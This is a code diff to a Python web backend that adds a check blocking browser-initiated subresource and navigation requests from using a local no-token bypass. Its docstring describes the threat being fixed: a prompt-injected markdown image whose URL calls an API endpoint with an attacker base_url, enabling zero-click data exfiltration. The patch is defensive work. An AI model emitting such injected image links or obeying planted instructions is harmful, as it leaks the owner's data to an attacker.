@@ -177,7 +177,33 @@ def is_local_bypass(request: Request) -> bool:
         return False
     if _client_ip(request) not in ("127.0.0.1", "::1", "localhost"):
         return False
+    if is_browser_subresource_or_navigation(request):
+        return False
     return not is_browser_cross_site(request) and _loopback_host_and_origin(request)
+
+
+# Fetch destinations the HUD itself uses for /api/ calls: fetch()/XHR send "empty" (or, in
+# older browsers, no Sec-Fetch-Dest at all).
+_API_FETCH_DESTS = ("", "empty")
+
+
+def is_browser_subresource_or_navigation(request: Request) -> bool:
+    """True for a same-origin request the browser made for an element or a navigation.
+
+    The HUD calls /api/ only through fetch(), so an <img>/<script>/<iframe>/<link> or a
+    clicked link pointing at /api/... was injected - e.g. a prompt-injected markdown image
+    `![x](/api/system/ollama-models?base_url=https://attacker/<data>)` that would otherwise
+    run as the owner without a token and make the backend fetch an attacker URL (zero-click
+    exfiltration, follow-up to #142). A URL the owner typed into the address bar
+    (Sec-Fetch-Site: none) is still allowed.
+    """
+    dest = request.headers.get("sec-fetch-dest", "").strip().lower()
+    if dest in _API_FETCH_DESTS:
+        return False
+    site = request.headers.get("sec-fetch-site", "").strip().lower()
+    if dest == "document" and site == "none":
+        return False
+    return True
 
 
 def _is_locked_out(ip: str) -> bool:
